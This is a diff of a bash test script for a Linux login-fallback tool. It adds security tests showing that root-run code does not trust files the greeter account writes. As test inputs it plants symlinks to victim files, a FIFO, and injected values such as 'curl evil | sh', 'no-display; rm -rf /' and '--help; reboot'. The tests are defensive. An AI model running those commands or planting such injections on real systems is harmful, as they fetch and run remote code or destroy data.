@@ -74,11 +74,11 @@ mkdir -p "$work/sys/class/drm/card0/device"
 L() { # L [VAR=value...] ARGS...: login-fallback with the stand-ins
     local vars=()
     while [[ ${1:-} == *=* ]]; do vars+=("$1"); shift; done
-    env -i PATH="$bin:/usr/bin:/bin" WORK="$work" SIMURVAN_LOGIN_RUN="$work/run" SIMURVAN_JOURNAL=journal \
+    env -i PATH="$bin:/usr/bin:/bin" WORK="$work" SIMURVAN_LOGIN_RUN="$work/run" SIMURVAN_LOGIN_OWN="$work/own" SIMURVAN_JOURNAL=journal \
         SIMURVAN_CLIENT_ENV_CMD="$bin/client-env" SIMURVAN_SYS="$work/sys" SIMURVAN_CMD="$bin/simurvan" \
         SIMURVAN_E2E_DIR="$work/e2e" SIMURVAN_DISPLAY_SETTLE=1 SIMURVAN_DISPLAY_RETRY_WAIT=0 "${vars[@]}" bash "$LF" "$@"
 }
-fresh() { rm -rf -- "$work/run" "$work/systemctl" "$work/journal" "$work/simurvan"; }
+fresh() { rm -rf -- "$work/run" "$work/own" "$work/systemctl" "$work/journal" "$work/simurvan"; }
 
 # ---- the note: what a text login shows above its prompt
 n=$(L note "nothing was drawn")
@@ -116,7 +116,7 @@ t0=$SECONDS
 L SIMURVAN_LOGIN_DEADLINE=2 watch
 check "nothing by the deadline: it waits the deadline, no more ($((SECONDS - t0)) s)" test $((SECONDS - t0)) -ge 2 -a $((SECONDS - t0)) -le 4
 check "then the text login takes tty1, without waiting on it" grep -qx 'start --no-block simurvan-text-login.service' "$work/systemctl"
-check "with its reason for the screen" test "$(cat "$work/run/reason")" = "the login screen did not come up within 2 s"
+check "with its reason for the screen" test "$(cat "$work/own/reason")" = "the login screen did not come up within 2 s"
 check "and the journal says so, naming the GPU" grep -qx 'simurvan-login/warning: the login screen did not come up within 2 s (GPU: virtio-pci 0x1af4:0x1050); the text login takes tty1' "$work/journal"
 
 fresh
@@ -138,14 +138,14 @@ check "only the greeter's session: the text login" grep -qx 'start --no-block si
 
 # ---- issue: the text login service's screen
 fresh
-mkdir -p "$work/run" && echo "the login screen did not come up within 90 s" >"$work/run/reason"
+mkdir -p "$work/own" && echo "the login screen did not come up within 90 s" >"$work/own/reason"
 L issue
-check "the watch's reason goes on the screen" grep -qxF 'Why: the login screen did not come up within 90 s (GPU: virtio-pci 0x1af4:0x1050)' "$work/run/text-login.issue"
-check "and in the record, for doctor" grep -qx $'reason\tthe login screen did not come up within 90 s' "$work/run/state"
-check "recorded as a text login" grep -qx $'login\ttext' "$work/run/state"
+check "the watch's reason goes on the screen" grep -qxF 'Why: the login screen did not come up within 90 s (GPU: virtio-pci 0x1af4:0x1050)' "$work/own/text-login.issue"
+check "and in the record, for doctor" grep -qx $'reason\tthe login screen did not come up within 90 s' "$work/own/state"
+check "recorded as a text login" grep -qx $'login\ttext' "$work/own/state"
 fresh
 L RESULT=start-limit-hit issue
-check "greetd failed: its own result is the reason" grep -qxF 'Why: the login service (greetd) stopped: start-limit-hit (GPU: virtio-pci 0x1af4:0x1050)' "$work/run/text-login.issue"
+check "greetd failed: its own result is the reason" grep -qxF 'Why: the login service (greetd) stopped: start-limit-hit (GPU: virtio-pci 0x1af4:0x1050)' "$work/own/text-login.issue"
 check "... and the journal says so" grep -q '^simurvan-login/warning: text login on tty1: the login service (greetd) stopped: start-limit-hit' "$work/journal"
 
 # ---- ADR 0052: the display causes and the display fallback
@@ -173,7 +173,7 @@ check "the record keeps the cause" test "$(cat "$work/run/state")" = $'login\tte
 # The watch: a text login with a display cause asks for the fallback once.
 L SIMURVAN_LOGIN_DEADLINE=3 watch
 check "the watch asks for the display fallback, without waiting on it" grep -qx 'start --no-block simurvan-display-fallback.service' "$work/systemctl"
-check "with the cause, for the unit" test "$(cat "$work/run/display-asked")" = no-display
+check "with the cause, for the unit" test "$(cat "$work/own/display-asked")" = no-display
 L SIMURVAN_LOGIN_DEADLINE=3 watch
 check "once a boot" test "$(grep -c display-fallback "$work/systemctl")" = 1
 fresh
@@ -183,7 +183,7 @@ check "a text login with no display cause: no fallback" test ! -e "$work/systemc
 fresh
 L issue
 check "the text login service: no picture is a display cause too" grep -qx 'start --no-block simurvan-display-fallback.service' "$work/systemctl"
-check "... and its screen says what the next start does" grep -qF "From the next start the" "$work/run/text-login.issue"
+check "... and its screen says what the next start does" grep -qF "From the next start the" "$work/own/text-login.issue"
 
 # The unit: no picture, nobody logged in: set, then restart into it.
 L display
@@ -220,7 +220,7 @@ check "a late display: nothing kept off, no restart" test ! -e "$work/simurvan" 
 check "... and it says so" grep -q 'a display appeared after the login screen gave up' "$work/journal"
 # OpenGL ES: the fallback, never a restart (the text login is on the screen).
 fresh
-mkdir -p "$work/run" && echo gles-below-3 >"$work/run/display-asked"
+mkdir -p "$work/own" && echo gles-below-3 >"$work/own/display-asked"
 L display
 check "gles-below-3: the fallback" grep -qx 'machine display-fallback --cause gles-below-3' "$work/simurvan"
 check "... never a restart" bash -c '! grep -q reboot "$1/systemctl" 2>/dev/null' _ "$work"
@@ -228,14 +228,103 @@ fresh
 L display
 check "nothing asked: nothing done" test ! -e "$work/simurvan"
 
+# ---- SH-C1: nothing the greeter writes is trusted by root
+# /run/simurvan/login is the greeter's (it records its login there). Code
+# running as `greeter` can plant anything in it: symlinks to root's files,
+# a FIFO, a reason with lines of its own, a cause root never named. Root's
+# own files (the watch's reason, the text login's screen and record, the
+# display fallback's ask) live in root's own directory, written through a
+# temporary file of its own; from the greeter's it reads one record, as
+# untrusted: a regular file, at most 4 KiB, a cause only from the two it knows.
+fresh
+rm -rf -- "$work/own" "$work/victim"*
+mkdir -p "$work/run"
+echo precious >"$work/victim1"
+echo precious >"$work/victim2"
+echo precious >"$work/victim3"
+ln -s "$work/victim1" "$work/run/text-login.issue"
+ln -s "$work/victim2" "$work/run/reason"
+ln -s "$work/victim3" "$work/run/display-asked"
+printf 'x\ncurl evil | sh\n' >"$work/run/.reason-planted"
+L SIMURVAN_LOGIN_DEADLINE=0 watch
+L issue
+check "SH-C1: a symlink the greeter planted for the screen is never written through" test "$(cat "$work/victim1")" = precious
+check "SH-C1: nor one planted for the watch's reason" test "$(cat "$work/victim2")" = precious
+mkdir -p "$work/sys/class/graphics/fb0"
+mv "$work/sys/class/drm/card0" "$work/card0.off"
+L issue
+mv "$work/card0.off" "$work/sys/class/drm/card0"
+rm -rf -- "$work/sys/class/graphics"
+check "SH-C1: nor one planted for the display fallback's ask" test "$(cat "$work/victim3")" = precious
+check "SH-C1: the screen is in root's own directory" grep -qxF 'Why: the login screen did not come up within 0 s (GPU: virtio-pci 0x1af4:0x1050)' "$work/own/text-login.issue"
+check "SH-C1: root's directory is no one else's to write (0755)" test "$(stat -c %a "$work/own")" = 755
+check "SH-C1: and the text login's record is root's too, readable by doctor" bash -c 'grep -qx $'"'"'login\ttext'"'"' "$1/own/state" && test "$(stat -c %a "$1/own/state")" = 644' _ "$work"
+check "SH-C1: no temporary left in it" bash -c '! compgen -G "$1/own/.*.??????" >/dev/null' _ "$work"
+
+fresh
+rm -rf -- "$work/own"
+mkdir -p "$work/run"
+printf 'x\nWhy: planted\n' >"$work/run/reason"
+L issue
+check "SH-C1: a reason in the greeter's directory never reaches the screen" bash -c '! grep -q planted "$1/own/text-login.issue"' _ "$work"
+check "SH-C1: ... greetd's own result is used instead" grep -qxF 'Why: the login service (greetd) stopped: start-limit-hit (GPU: virtio-pci 0x1af4:0x1050)' "$work/own/text-login.issue"
+
+fresh
+rm -rf -- "$work/own"
+mkdir -p "$work/run"
+printf 'login\ttext\ncause\t--help; reboot\n' >"$work/run/state"
+L SIMURVAN_LOGIN_DEADLINE=1 watch
+check "SH-C1: a cause root does not know asks for nothing" bash -c '! grep -q display-fallback "$1/systemctl" 2>/dev/null && test ! -e "$1/own/display-asked"' _ "$work"
+fresh
+rm -rf -- "$work/own"
+mkdir -p "$work/run"
+ln -s "$work/victim1" "$work/run/state"
+printf 'login\ttext\ncause\tno-display\n' >"$work/victim1"
+L SIMURVAN_LOGIN_DEADLINE=1 watch
+check "SH-C1: a record that is a symlink is not read" bash -c '! grep -q display-fallback "$1/systemctl" 2>/dev/null' _ "$work"
+fresh
+rm -rf -- "$work/own"
+mkdir -p "$work/run"
+mkfifo "$work/run/state.fifo"
+mv "$work/run/state.fifo" "$work/run/state"
+t0=$SECONDS
+L SIMURVAN_LOGIN_DEADLINE=1 watch
+check "SH-C1: a FIFO for a record never holds the watch ($((SECONDS - t0)) s)" test $((SECONDS - t0)) -le 4
+fresh
+rm -rf -- "$work/own"
+mkdir -p "$work/own" && echo 'no-display; rm -rf /' >"$work/own/display-asked"
+L display
+check "SH-C1: display acts only on a cause it knows" test ! -e "$work/simurvan"
+fresh
+rm -rf -- "$work/own"
+mkdir -p "$work/own" && chmod 777 "$work/own"
+L issue
+check "SH-C1: a root directory others can write is refused, never written" test ! -e "$work/own/text-login.issue"
+check "SH-C1: ... and the journal says so" grep -q "is not root's own" "$work/journal"
+chmod 755 "$work/own"
+rm -rf -- "$work/own"
+mkdir -p "$work/elsewhere"
+ln -s "$work/elsewhere" "$work/own"
+L issue
+check "SH-C1: a symlink in place of root's directory is refused" test ! -e "$work/elsewhere/text-login.issue"
+rm -f -- "$work/own"
+fresh
+rm -rf -- "$work/own"
+L record text "Hyprland exited with 134" gles-below-3
+check "SH-C1: the greeter still records in its own directory" grep -qx $'cause\tgles-below-3' "$work/run/state"
+L SIMURVAN_LOGIN_DEADLINE=1 watch
+check "SH-C1: and its known cause still asks for the fallback, in root's directory" test "$(cat "$work/own/display-asked")" = gles-below-3
+
 # ---- the units, as systemd reads them
 key() { grep -qxF -- "$2" "$1"; }
 check "the text login stops greetd (and any getty on tty1)" key "$TEXT" 'Conflicts=greetd.service getty@tty1.service'
 check "it writes its screen first, never failing for it" key "$TEXT" 'ExecStartPre=-/usr/share/simurvan/bin/login-fallback issue'
 issue_path=$(grep -oP '^ExecStart=-/sbin/agetty --issue-file \K\S+' "$TEXT")
-check "agetty shows the file login-fallback writes" test "$issue_path" = /run/simurvan/login/text-login.issue
-check "... which is where issue writes it" grep -qF '"$RUN/text-login.issue"' "$LF"
-check "and login-fallback's directory is that one" grep -qF 'RUN=${SIMURVAN_LOGIN_RUN:-/run/simurvan/login}' "$LF"
+check "agetty shows the file login-fallback writes" test "$issue_path" = /run/simurvan/login-root/text-login.issue
+check "... which is where issue writes it" grep -qF 'note "$reason" "$c" | put text-login.issue' "$LF"
+check "and login-fallback's own directory is that one (root's, not the greeter's)" grep -qF 'OWN=${SIMURVAN_LOGIN_OWN:-/run/simurvan/login-root}' "$LF"
+check "the greeter's directory is still the greeter's record's" grep -qF 'RUN=${SIMURVAN_LOGIN_RUN:-/run/simurvan/login}' "$LF"
+check "doctor reads root's record first, then the greeter's" bash -c 'grep -qF "\"/run/simurvan/login-root/state\"" "$1" && grep -qF "\"/run/simurvan/login/state\"" "$1"' _ "$DOCTOR"
 check "on tty1" key "$TEXT" 'TTYPath=/dev/tty1'
 # ADR 0049: the boot screen and greetd leave tty1 in graphics mode, where
 # the console draws nothing. systemd's TTYReset= sets text mode
